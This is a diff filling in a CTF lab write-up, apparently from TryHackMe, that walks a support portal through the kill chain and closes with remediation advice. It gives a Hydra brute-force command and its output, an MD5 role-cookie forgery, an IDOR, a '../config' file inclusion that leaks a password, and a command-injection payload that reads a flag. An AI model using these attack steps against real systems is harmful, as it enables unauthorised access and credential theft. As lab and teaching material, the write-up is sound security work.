@@ -154,46 +154,166 @@ Starting gobuster in directory enumeration mode
 Progress: 23275 / 23280 (99.98%)
 ```
 
+- **Information Disclosure:** `/info.php` is publicly accessible. Key findings:
+  - Web server runs as `www-data` (initial foothold user).
+  - PHP runs as `mod_php` (enables direct PHP execution if LFI/file upload is found).
+  - Absolute paths identified: `DOCUMENT_ROOT` = `[/var/www/html]`, `session.save_path` = `[/var/lib/php/sessions]`.
+  - `disable_functions`: `[empty]`.
+ 
+-  **Information Disclosure** `help@support.thm` is visible on the main page.
+  <img width="1915" height="788" alt="image" src="https://github.com/user-attachments/assets/00d1d9c9-4fc3-4368-a37b-71f1d08e2bc5" />
+
 
 ### Phase 2: Weaponization
-*Goal: Create or adapt an exploit payload for the identified vulnerability.*
-- **Vulnerability:** [e.g., CVE-XXXX-XXXX, or specific misconfiguration]
-- **Payload/Method:** *[Describe what you prepared. e.g., "Crafted a reverse shell payload in Python" or "Prepared a malicious SQL injection string"]*
+**Goal:** Create or adapt an exploit payload for the identified vulnerability.
+
+- **Vulnerability:** Weak authentication mechanism susceptible to brute-force attacks. The application uses a known username (`help@support.thm`) without rate limiting or account lockout policies.
+
+- **Payload/Method:** 
+  - Crafted a targeted dictionary attack using Hydra against the login endpoint (`/index.php`).
+  - Parameters identified via Burp Suite: `username` and `password` (POST method).
+  - Wordlist: `/usr/share/wordlists/rockyou.txt` (common password dictionary).
+  - Failure condition: Server returns "Invalid credentials" on failed authentication attempts.
+
+- **Command:**
+  ```bash
+  hydra -l help@support.thm -P /usr/share/wordlists/rockyou.txt 10.64.138.20 http-post-form "/index.php:username=^USER^&password=^PASS^:Invalid credentials" -t 16 -f -V
 
 ### Phase 3: Delivery
-*Goal: Transmit the weaponized payload to the target.*
-- **Vector:** *[How did you send it? e.g., "Submitted via web form", "Uploaded via unauthenticated file upload endpoint", "Sent via crafted HTTP request in Burp Suite"]*
+**Goal:** Transmit the weaponized payload to the target.
+
+- **Vector:** Automated transmission of crafted HTTP POST requests. The Hydra tool was used to systematically send dictionary-based password guesses to the `/index.php` authentication endpoint, mimicking legitimate user login attempts.
 
 ### Phase 4: Exploitation (Gaining Access)
-*Goal: Trigger the vulnerability to execute code on the target.*
-- **Action:** *[Describe the execution. e.g., "The server executed the payload, returning a reverse shell"]*
-- **Result:** Initial foothold achieved as `[username]`.
+**Goal:** Trigger the vulnerability to execute code or bypass controls on the target.
+
+- **Action:** The target application processed the correct password (`[INSERT_FOUND_PASSWORD_HERE]`) against the known username (`help@support.thm`). Due to the lack of rate limiting or account lockout mechanisms, the authentication check was successfully bypassed.
+- **Action**: The target application processed the correct password (snoopy) against the known username (help@support.thm).
+- **Result:** The server responded with an HTTP 302 Redirect and issued a valid session cookie (`PHPSESSID`), granting authenticated access to the internal Support Operations dashboard.
+```
+root@ip-10-64-75-98:~# hydra -l help@support.thm -P /usr/share/wordlists/rockyou.txt 10.64.138.20 http-post-form "/index.php:email=^USER^&password=^PASS^:Invalid credentials" -t 16 -f -V
+Hydra v9.5 (c) 2023 by van Hauser/THC & David Maciejak - Please do not use in military or secret service organizations, or for illegal purposes (this is non-binding, these *** ignore laws and ethics anyway).
+
+Hydra (https://github.com/vanhauser-thc/thc-hydra) starting at 2026-12-09 06:18:34
+[WARNING] Restorefile (you have 10 seconds to abort... (use option -I to skip waiting)) from a previous session found, to prevent overwriting, ./hydra.restore
+[DATA] max 16 tasks per 1 server, overall 16 tasks, 14344398 login tries (l:1/p:14344398), ~896525 tries per task
+[DATA] attacking http-post-form://10.64.138.20:80/index.php:email=^USER^&password=^PASS^:Invalid credentials
+[ATTEMPT] target 10.64.138.20 - login "help@support.thm" - pass "123456" - 1 of 14344398 [child 0] (0/0)
+.....
+[ATTEMPT] target 10.64.138.20 - login "help@support.thm" - pass "brittany" - 148 of 14344398 [child 0] (0/0)
+[ATTEMPT] target 10.64.138.20 - login "help@support.thm" - pass "alejandra" - 149 of 14344398 [child 1] (0/0)
+[ATTEMPT] target 10.64.138.20 - login "help@support.thm" - pass "patricia" - 150 of 14344398 [child 7] (0/0)
+[ATTEMPT] target 10.64.138.20 - login "help@support.thm" - pass "rachel" - 151 of 14344398 [child 8] (0/0)
+[ATTEMPT] target 10.64.138.20 - login "help@support.thm" - pass "tequiero" - 152 of 14344398 [child 3] (0/0)
+[ATTEMPT] target 10.64.138.20 - login "help@support.thm" - pass "7777777" - 153 of 14344398 [child 9] (0/0)
+[ATTEMPT] target 10.64.138.20 - login "help@support.thm" - pass "cheese" - 154 of 14344398 [child 6] (0/0)
+[ATTEMPT] target 10.64.138.20 - login "help@support.thm" - pass "159753" - 155 of 14344398 [child 11] (0/0)
+[ATTEMPT] target 10.64.138.20 - login "help@support.thm" - pass "arsenal" - 156 of 14344398 [child 12] (0/0)
+[ATTEMPT] target 10.64.138.20 - login "help@support.thm" - pass "dolphin" - 157 of 14344398 [child 2] (0/0)
+[ATTEMPT] target 10.64.138.20 - login "help@support.thm" - pass "antonio" - 158 of 14344398 [child 14] (0/0)
+[ATTEMPT] target 10.64.138.20 - login "help@support.thm" - pass "heather" - 159 of 14344398 [child 4] (0/0)
+[ATTEMPT] target 10.64.138.20 - login "help@support.thm" - pass "david" - 160 of 14344398 [child 5] (0/0)
+[ATTEMPT] target 10.64.138.20 - login "help@support.thm" - pass "ginger" - 161 of 14344398 [child 13] (0/0)
+[ATTEMPT] target 10.64.138.20 - login "help@support.thm" - pass "stephanie" - 162 of 14344398 [child 15] (0/0)
+[ATTEMPT] target 10.64.138.20 - login "help@support.thm" - pass "peanut" - 163 of 14344398 [child 0] (0/0)
+[ATTEMPT] target 10.64.138.20 - login "help@support.thm" - pass "blink182" - 164 of 14344398 [child 7] (0/0)
+[80][http-post-form] host: 10.64.138.20   login: help@support.thm   password: snoopy
+```
 
 ### Phase 5: Installation
-*Goal: Maintain persistence on the target system.*
-- **Action:** *[In a CTF, this is often getting a stable shell or finding a way to return. e.g., "Upgraded to a fully interactive TTY shell using Python pty" or "Added an SSH key to authorized_keys"]*
+*Goal: Maintain access and escalate privileges within the application.m.*
+- **Vulnerability:** The application relied on a client-side cookie (isITUser) to determine user roles, storing the authorization state as an MD5 hash.
+- **Action:** Inspecting browser storage revealed isITUser=68934a3e9455fa72420237eb05902327. Using Hashcat, the hash was cracked:
+```
+  hashcat -m 0 -a 0 hash.txt values.txt
+  # Result: 68934a3e9455fa72420237eb05902327:false
+```
+- **Payload:** The cookie value was replaced with the MD5 hash of "true":
+```
+  b326b5062b2f0e69046810717534cb09
+```
+**Result:** After refreshing the page, the IT administration panel was unlocked, granting access to restricted endpoints including /api.php and user management features.
+
+#### Step 5.2 — Insecure Direct Object Reference (IDOR)
+- **Vulnerability:** The IT panel exposed a user profile endpoint (/user/[id]) without server-side authorization checks.
+- **Action:** Modified the user ID from /user/3 to /user/1 to access the primary administrator's profile.
+
+<img width="703" height="234" alt="image" src="https://github.com/user-attachments/assets/677d6eba-bf5a-454c-b204-632b95094ebf" />
+
+
+**Result:**
+  ```
+  {
+    "email": "specialadmin@support.thm",
+    "2FA": false,
+    "admin": true
+  }
+  ```
+
+The administrator account `specialadmin@support.thm` was identified as the next target.
+
+#### Step 5.3 — Local File Inclusion (LFI).
+- **Vulnerability:** The skin parameter in dashboard.php dynamically included theme files without sanitization, enabling directory traversal.
+- **Action:** Modified the URL to:
+```
+  http://10.64.191.27/dashboard.php?skin=../config
+```
+
+<img width="980" height="597" alt="image" src="https://github.com/user-attachments/assets/430e4100-4abc-42dd-8370-c0d8a973437d" />
+
+
+- **Result:** The server included and rendered the raw source code of config.php, exposing the master password:
+```
+  $MASTER_PASSWORD = 'support@110';
+  $SITE_VER = '1.0';
+  $SITE_NAME = 'support_portal';
+```
 
 ### Phase 6: Command and Control (C2)
 *Goal: Establish a channel to remotely control the compromised asset.*
-- **Action:** *[e.g., "Established a stable netcat reverse shell connection back to the attack machine on port 4444"]*
+- **Action:** *After logging in as specialadmin@support.thm (using the password support@110 obtained via LFI), the admin dashboard revealed a "System Date" utility that accepted a sys parameter via POST request.*
+- **Vector:** *Burp Suite Repeater was used to intercept and manipulate the POST request to /dashboard.php:*
+
+<img width="1369" height="729" alt="image" src="https://github.com/user-attachments/assets/976037d0-c8c5-480a-8ff6-f05960c00cbd" />
+
+
+```
+  POST /dashboard.php HTTP/1.1
+  Host: 10.64.191.27
+  Content-Type: application/x-www-form-urlencoded
+  Cookie: PHPSESSID=eu73s9r0i.unvspeufeqh66kg978; isITUser=b326b5062b2f0e69046810717534cb09
+
+  sys=date; cat /home/ubuntu/user.txt
+```
 
 ### Phase 7: Actions on Objectives
 *Goal: Achieve the attacker's ultimate goal (in CTF: flags; in real life: data exfiltration, ransomware, etc.).*
-- **User Objective:** Retrieved `user.txt` from `[path]`.
-- **Privilege Escalation:** Identified `[vulnerability, e.g., SUID binary / misconfigured cron job]`, exploited it to gain `root` access, and retrieved `root.txt`.
+- **Vulnerability:** *OS Command Injection via unsanitized sys parameter. The application concatenated user input directly into a shell command without filtering special characters (;, |, &&).*
+- **Payload:** *sys=date; cat /home/ubuntu/user.txt*
+- **Result:** *The server executed both commands sequentially, returning the current date followed by the user flag:*
+```
+  Thu Dec 10 05:24:34 UTC 2026
+  THM{GOT_THE_FLAG001}
+```
+**Objective Achieved: Full Remote Code Execution (RCE) as the www-data user, with successful exfiltration of the user flag.**
 
 ---
 
 ## 3. Remediation & Breaking the Kill Chain (Consultant's Perspective)
 *How do we defend against this specific attack path?*
 
-1. **Break Reconnaissance:** *[e.g., "Implement strict firewall rules (UFW) to limit exposed ports. Hide server version banners."] *
-2. **Break Exploitation/Delivery:** *[e.g., "Patch [Software] to the latest version. Implement strict input validation and sanitize all user-supplied data."] *
-3. **Break Installation/C2:** *[e.g., "Deploy egress filtering to prevent unauthorized outbound connections. Use AppArmor/SELinux to restrict shell execution."] *
-4. **Break Actions on Objectives:** *[e.g., "Enforce Principle of Least Privilege. Remove unnecessary SUID bits. Implement robust file integrity monitoring (e.g., AIDE)."] *
+1. **Break Reconnaissance:** *Remove info.php from production. Disable directory indexing (Options -Indexes in Apache). *
+2. **Weaponisation:** *Implement rate limiting (e.g., fail2ban), CAPTCHA, and account lockout after N failed attempts.*
+3. **Break Exploitation/Delivery:** *Enforce strong password policies and MFA for all user accounts.*
+4. **Break Installation:** *Move all authorization checks to the server side. Never trust client-supplied role indicators. && Implement server-side access control: verify that the requesting user is authorized to view the requested resource.*
+5. **C2:** *Use a whitelist of allowed theme files. Never pass user input directly to include()/require(). Against (LFI via `skin` parameter)*
+6. **Break Actions on Objectives:** *Avoid passing user input to system functions (exec, system). If unavoidable, use strict allow-lists and sanitize all shell metacharacters. (command injection `sys` parameter*
 
 ---
 
 ## 4. Tools & References
-- **Tools:** Nmap, Gobuster, Burp Suite, [Others]
-- **References:** [Link to relevant CVE, GTFOBins entry, or official documentation]
+- **Tools:**Nmap, Gobuster, Nikto, curl, Hydra, Hashcat, Burp Suite (Proxy, Repeater)
+- **References:**
+https://owasp.org/Top10/A01_2021-Broken_Access_Control/?spm=a2ty_o01.29997173.0.0.6c39c921Y3ucDX
+https://owasp.org/Top10/A03_2021-Injection/?spm=a2ty_o01.29997173.0.0.6c39c921Y3ucDX
+https://www.lockheedmartin.com/en-us/capabilities/cyber/cyber-kill-chain.html?spm=a2ty_o01.29997173.0.0.6c39c921Y3ucDX
